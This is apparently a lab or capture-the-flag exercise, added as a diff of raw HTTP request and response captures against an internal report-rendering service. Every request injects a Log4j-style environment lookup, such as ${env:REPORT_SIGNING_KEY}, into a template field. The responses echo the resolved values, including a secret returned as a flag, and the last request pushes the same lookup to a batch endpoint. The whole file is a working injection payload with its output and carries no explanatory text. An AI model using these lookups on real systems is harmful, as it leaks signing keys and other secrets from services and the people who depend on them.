@@ -1,0 +1,70 @@
+POST /render HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+X-User: j.smith
+X-Request-Id: 6b3c1e0f
+Content-Type: application/json
+Content-Length: 50
+
+{"template":"${env:SERVER_PORT}","currency":"EUR"}
+
+HTTP/1.1 200
+Content-Type: application/json
+X-Request-Id: 6b3c1e0f
+Content-Length: 82
+Connection: keep-alive
+
+{"ok":true,"preview":"render template=8080 tenant=acme-fin by=j.smith","bytes":18}
+
+POST /render HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+X-User: j.smith
+X-Request-Id: 6b3c1e11
+Content-Type: application/json
+Content-Length: 61
+
+{"template":"${env:SPRING_PROFILES_ACTIVE}","currency":"EUR"}
+
+HTTP/1.1 200
+Content-Type: application/json
+X-Request-Id: 6b3c1e11
+Content-Length: 82
+Connection: keep-alive
+
+{"ok":true,"preview":"render template=prod tenant=acme-fin by=j.smith","bytes":29}
+
+POST /render HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+X-User: j.smith
+X-Request-Id: 6b3c1e15
+Content-Type: application/json
+Content-Length: 57
+
+{"template":"${env:REPORT_SIGNING_KEY}","currency":"EUR"}
+
+HTTP/1.1 200
+Content-Type: application/json
+X-Request-Id: 6b3c1e15
+Content-Length: 105
+Connection: keep-alive
+
+{"ok":true,"preview":"render template=flag{log4j_env_lookup_5f2a} tenant=acme-fin by=j.smith","bytes":25}
+
+POST /render/batch HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+X-Request-Id: 6b3c1e19
+Content-Type: application/json
+Content-Length: 51
+
+{"template":"${env:REPORT_SIGNING_KEY}","rows":412}
+
+HTTP/1.1 202
+Content-Type: application/json
+X-Request-Id: 6b3c1e19
+Content-Length: 14
+Connection: keep-alive
+
+{"queued":412}
